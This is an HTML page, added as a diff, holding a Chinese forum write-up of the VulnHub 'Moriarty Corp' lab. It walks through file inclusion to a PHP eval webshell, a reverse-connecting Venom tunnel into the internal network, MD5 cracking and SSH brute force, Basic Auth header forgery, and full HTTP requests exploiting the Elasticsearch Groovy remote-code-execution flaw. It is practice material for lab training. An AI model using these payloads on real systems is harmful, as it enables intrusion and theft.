@@ -1,0 +1,385 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>vulnhub_内网渗透测试记录</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>vulnhub_内网渗透测试记录</h1>
+
+<div class="meta">
+
+作者：Pdsdt
+
+<br>
+
+发布时间：2020-06-09 14:56:48
+
+<br>
+
+浏览：11448
+
+&nbsp;&nbsp;
+
+评论：24
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">vulnhub_内网渗透测试记录</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-06-09 14:56:48</span>
+<span class="meta_comments"><a href="articles-56699.html#comments">24</a></span>
+                        <span class="meta_author"><a href="members-profile-12667.html" title="Pdsdt" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Pdsdt</a></span>
+                        <span class="meta_eyes">11448</span>
+                        <span class="meta_thumbs_up">5</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><hr>
+<h2>Moriarty Corp</h2>
+<hr>
+<p>昨天刚写完一篇内网渗透测试的文章，表哥们闲暇的时候可以玩玩练练手，难度不大，主要还是网络的配置比较耗费时间。</p>
+<h3>主要考察知识点</h3>
+<pre><code>        文件包含
+        内网穿透
+        命令上传
+        弱口令
+        更改权限
+        HTTP协议Header
+        ElasticSearch-CVE
+        暴力破解</code></pre>
+<h3>网络拓扑</h3>
+<p>写完之后把靶机的网络拓扑也做了一下</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091427887fb0c103c717e6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091427887fb0c103c717e6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>写在之前</h3>
+<p>这次用的虚拟机是VM_VirtualBox,第一次用，配置了许久，因为靶机是内网环境，所以有些网络配置需要手动调整</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609142882d29ed8a2365a91.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609142882d29ed8a2365a91.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>网络配置设置成如上，再次扫描IP，根据MAC地址就可以找到我们的靶机IP了。</p>
+<p>靶机下载地址：</p>
+<p><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.vulnhub.com%2Fentry%2Fboredhackerblog-moriarty-corp%2C456%2F" title="" target="_blank">BoredHackerBlog: Moriarty Corp</a></p>
+<h2>渗透过程</h2>
+<h3>IP发现</h3>
+<p>这里使用的windows的环境进行渗透测试，使用Advanced_IP_Scanner进行内网IP扫描</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20060914297970f475d6bec1f5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20060914297970f475d6bec1f5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>根据MAC地址发现IP，对获取到的IP进行端口扫描</p>
+<h3>端口扫描</h3>
+<p>这里使用的是御剑端口扫描器进行发现</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091429a26ef4381ae05e02.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091429a26ef4381ae05e02.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现存在8000端口和9000端口可疑端口，尝试进行WEB访问</p>
+<h3>WEB渗透</h3>
+<p>访问8000端口</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091430714c483dee13d980.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091430714c483dee13d980.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>是一个提交flag的页面，同时显示了我们的任务进度，首先根据提示提交第一个flag</p>
+<p>再次显示新的提示</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609143066c2da9a06a85a32.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609143066c2da9a06a85a32.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>结合强大的百度翻译和谷歌翻译，大概明白了让我们从80端口开始渗透，然后在此提交flag，这个时候再次访问80端口</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091431f01c4b2d63b7399f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091431f01c4b2d63b7399f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>已经可以成功访问了，正式开始我们的渗透过程</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091431ee0ea418afd64d7e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091431ee0ea418afd64d7e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>根据url发现疑似存在文件包含漏洞，尝试读取一下敏感数据</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091431599b6d75014e1248.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091431599b6d75014e1248.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>成功读取/etc/passwd文件，我们构造一下查看能否远程包含webshell</p>
+<p>首先在本地服务器构造webshell</p>
+<pre><code>&lt;?php
+eval($_REQUEST['pdsdt']);
+echo 'Welcome Hacker';
+phpinfo();
+?&gt;</code></pre>
+<p>尝试远程文件包含</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091431ca909af92a41a06c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091431ca909af92a41a06c.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>成功包含远程文件，使用蚁剑链接webshell</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609143272d0a212f20db032.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609143272d0a212f20db032.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>找寻flag和下一步的信息</p>
+<p>在根目录下发现flag文件</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091434407b916bc81bf5f5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091434407b916bc81bf5f5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>在8000页面进行提交，提交完毕之后再次给了我们提示</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091434afbc63edf79b6b74.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091434afbc63edf79b6b74.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>大概意思就是告诉我们网站的web服务已经没有什么有价值的信息了，下一步需要内网渗透，同时给了我们内网的网段，下一步就是转发流量进行内网渗透了</p>
+<h3>内网渗透-设置代理</h3>
+<p>设置内网代理，这里设置内网代理的方式有很多种，也可以使用MSF全程进行测试，因为为了方便，这里使用的是Venom&amp;proxifier进行流量转发</p>
+<p>首先上传agent服务端节点</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091434011454436a864a26.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091434011454436a864a26.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>在windows端启动admin程序监听</p>
+<pre><code class="language-shell">admin.exe -lport 9999</code></pre>
+<p>在agent端修改程序权限为777，并执行命令</p>
+<pre><code class="language-shell">./agent_linux_x64 -rhost 192.168.1.101 -rport 9999</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091434308583fec6c3c66f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091434308583fec6c3c66f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>成功监听到数据</p>
+<p>设置sock5代理</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091434e9d28c0a1f7826a8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091434e9d28c0a1f7826a8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>设置proxifier</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609143694612cd54361a9b6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609143694612cd54361a9b6.png" class="size-full visible animated" width="441px"></a></div><p></p>
+<p>尝试内网访问靶机</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20060914371618000814d44d42.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20060914371618000814d44d42.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>成功访问</p>
+<p>下一步进行具体的内网漫游了</p>
+<p>首先获取一下内网存活的靶机，根据题目提示的网段进行扫描</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609143793bc0209538c867e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609143793bc0209538c867e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现172.17.0.4的靶机存在web页面，尝试访问一下</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609143781741e313d2e8ca5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609143781741e313d2e8ca5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现是一个上传文件的点，同时需要我们输入密码才能成功上传，先burp抓包，跑一下常见的弱口令</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20060914376e17efc78c556a37.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20060914376e17efc78c556a37.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>抓到包了，尝试fuzz一下密码</p>
+<p>当尝试弱口令password时，显示成功上传...</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609143973de79cdc4e8ac1f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609143973de79cdc4e8ac1f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>根据反馈的页面，尝试访问我们的webshell</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091439b2dc55481c0c5a3a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091439b2dc55481c0c5a3a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>代码执行成功，说明成功上传，蚁剑连接一下</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091439b80d07bd40e8962f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091439b80d07bd40e8962f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>再次找到一个flag文件，尝试在8000页面提交</p>
+<p>页面再次给出了提示</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091439f97bf94a09e7da42.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091439f97bf94a09e7da42.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>大概的意思就是给了我们用户名和加密的密码，让破解这些hash加密的密码后尝试ssh登陆</p>
+<pre><code>username:
+root
+toor
+admin
+mcorp
+moriarty</code></pre>
+<pre><code>password:
+63a9f0ea7bb98050796b649e85481845
+7b24afc8bc80e548d66c4e7ff72171c5
+5f4dcc3b5aa765d61d8327deb882cf99
+21232f297a57a5a743894a0e4a801fc3
+084e0343a0486ff05530df6c705c8bb4
+697c6cc76fdbde5baccb7b3400391e30
+8839cfc8a0f24eb155ae3f7f205f5cbc
+35ac704fe1cc7807c914af478f20fd35
+b27a803ed346fbbf6d2e2eb88df1c51b
+08552d48aa6d6d9c05dd67f1b4ba8747</code></pre>
+<p>同时提示我们密码需要暴力枚举，二话不说使用<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fcmd5.com%2F" title="" target="_blank">cmd5</a>和<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.somd5.com%2F" title="" target="_blank">somd5</a>,最后查询的结果：</p>
+<table>
+<thead>
+<tr>
+<th style="text-align: center;">hash值</th>
+<th style="text-align: center;">明文</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: center;">63a9f0ea7bb98050796b649e85481845</td>
+<td style="text-align: center;">root</td>
+</tr>
+<tr>
+<td style="text-align: center;">7b24afc8bc80e548d66c4e7ff72171c5</td>
+<td style="text-align: center;">toor</td>
+</tr>
+<tr>
+<td style="text-align: center;">5f4dcc3b5aa765d61d8327deb882cf99</td>
+<td style="text-align: center;">password</td>
+</tr>
+<tr>
+<td style="text-align: center;">21232f297a57a5a743894a0e4a801fc3</td>
+<td style="text-align: center;">admin</td>
+</tr>
+<tr>
+<td style="text-align: center;">084e0343a0486ff05530df6c705c8bb4</td>
+<td style="text-align: center;">guest</td>
+</tr>
+<tr>
+<td style="text-align: center;">697c6cc76fdbde5baccb7b3400391e30</td>
+<td style="text-align: center;">MORIARTY</td>
+</tr>
+<tr>
+<td style="text-align: center;">8839cfc8a0f24eb155ae3f7f205f5cbc</td>
+<td style="text-align: center;">MCORP</td>
+</tr>
+<tr>
+<td style="text-align: center;">35ac704fe1cc7807c914af478f20fd35</td>
+<td style="text-align: center;">mcorp</td>
+</tr>
+<tr>
+<td style="text-align: center;">b27a803ed346fbbf6d2e2eb88df1c51b</td>
+<td style="text-align: center;">weapons</td>
+</tr>
+<tr>
+<td style="text-align: center;">08552d48aa6d6d9c05dd67f1b4ba8747</td>
+<td style="text-align: center;">moriarty</td>
+</tr>
+</tbody>
+</table>
+<p>再次扫描一下内网存在22端口的机子</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20060914390eac9af2af72d36d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20060914390eac9af2af72d36d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现172.17.0.5的SSH端口是开放的，根据获取到的信息构造字典，使用SSH爆破工具进行爆破（最后使用Hydra进行爆破成功的）</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20060914414e913fdd8e6a42f6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20060914414e913fdd8e6a42f6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>获取到密码为：</p>
+<pre><code>root / weapons</code></pre>
+<p>使用xshell进行登陆</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091441bef3dd3525bf7945.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091441bef3dd3525bf7945.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>再次获取到flag</p>
+<p>我们在8000端口进行提交，再次更新了提示</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091441109ed01a35747365.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091441109ed01a35747365.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>大概意思就是内网里面还有个聊天的程序，端口不在80让我们扫描一下他指定的几个端口，同时给了一个账户，让我们获取管理员用户的记录，先用指定的端口扫描一下网段</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091441f7f777e4bb051689.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091441f7f777e4bb051689.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现172.17.0.6的8000端口是开放的，尝试访问一下</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091442a7abb33afd76c5cf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091442a7abb33afd76c5cf.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>提示我们需要登陆，根据刚才提示给我们的账户进行登陆</p>
+<pre><code>Here are the credentials our agent has obtained from another source:
+username: buyer13
+password: arms13</code></pre>
+<p>登陆成功</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091443e08892e1a3cfc5e2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091443e08892e1a3cfc5e2.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现网站有两个功能，查看聊天记录，修改密码，尝试访问修改密码页面，抓一下包，看看是否存在任意用户密码重置</p>
+<p>修改用户名为admin</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20060914433453c422846a76c6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20060914433453c422846a76c6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>浏览数据包，发现在header头中存在问题</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609144319fa998243cd4fbb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609144319fa998243cd4fbb.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<pre><code class="language-http">Authorization: Basic YnV5ZXIxMzphcm1zMTM=</code></pre>
+<p>解密一下</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609144371cb0e0af546031f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609144371cb0e0af546031f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>携带的是用户的姓名和密码，我们尝试构造一下管理员的身份并修改密码为admin</p>
+<pre><code class="language-http">Authorization: Basic YWRtaW46YWRtaW4=</code></pre>
+<p>回到web页面，重新登陆，或者更改header头访问</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091444a1aece6d508800dc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091444a1aece6d508800dc.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091447381655c0e3c9434d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091447381655c0e3c9434d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>成功登陆admin用户，访问chats</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609144747dc1734d0dfa62b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609144747dc1734d0dfa62b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>再次获取到flag，提交</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091448d51ecded6839350a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091448d51ecded6839350a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>我看了半天，这不是ES嘛，最近做项目正在用的东西，真是巧儿他妈给巧儿开门，巧儿到家了，扫描一下网段的9200端口</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20060914471faa17786063f026.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20060914471faa17786063f026.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>访问一下页面，标准的ES搜索页面</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091447f6b7021613b08f90.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091447f6b7021613b08f90.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>尝试一下ES的任意代码执行漏洞</p>
+<p>构造数据包，创建一条数据</p>
+<pre><code class="language-http">POST /mitian/mitian6/ HTTP/1.1
+Host: 172.17.0.7:9200
+Content-Length: 19
+Pragma: no-cache
+Cache-Control: no-cache
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.97 Safari/537.36
+Origin: http://172.17.0.7:9200
+Content-Type: text/plain
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+Referer: http://172.17.0.7:9200/mitian/mitian6/
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9
+Connection: close
+
+{  "name": "pdsdt"}</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20060914490c5415a3e45dd8a7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20060914490c5415a3e45dd8a7.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>之后再search页面进行构造</p>
+<pre><code class="language-http">POST /_search?pretty HTTP/1.1
+Host: 172.17.0.7:9200
+Content-Length: 156
+Pragma: no-cache
+Cache-Control: no-cache
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.97 Safari/537.36
+Origin: http://172.17.0.7:9200
+Content-Type: text/plain
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+Referer: http://172.17.0.7:9200/mitian/mitian6/
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9
+Connection: close
+
+{"size":1, "script_fields": {"lupin":{"lang":"groovy","script": "java.lang.Math.class.forName(\"java.lang.Runtime\").getRuntime().exec(\"ls\").getText()"}}}</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609144975660c4986d67aa6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609144975660c4986d67aa6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>成功执行命令，读取一下flag</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200609144959b0bb1489790665.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200609144959b0bb1489790665.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>成功获取到flag文件，提交</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006091449ceae49cc9e6dd031.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006091449ceae49cc9e6dd031.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>显示任务完成，并将我们的IP加入了黑名单，真就卸磨杀驴</p>
+<h3>总结</h3>
+<p>这个靶机花了我大半天的时间，主要还是在网络配置上面的捯饬，内网的靶机每一个都不太难，重要的就是如何通过流量转发后正确的使用一些工具达到扫描端口爆破服务的目的，总体的收获还是挺大的，虽然和真实环境相比确实差别较大，但刚好最近就在用ES这方面的产品，也趁着这个机会对于ES的相关漏洞也加强了学习。</p>
+<h3>问题</h3>
+<p>最后还有点相关的问题想问问表哥们，今年护网第一次做蓝方，没有太大的经验，想问问表哥们有没有相关的蓝方防守文章可以拜读一下，小弟也就会个简单的封IP了。</p>
+<hr></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/26/67_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12667.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Pdsdt</span></a><span class="posts">14篇文章</span><span class="posts">449篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
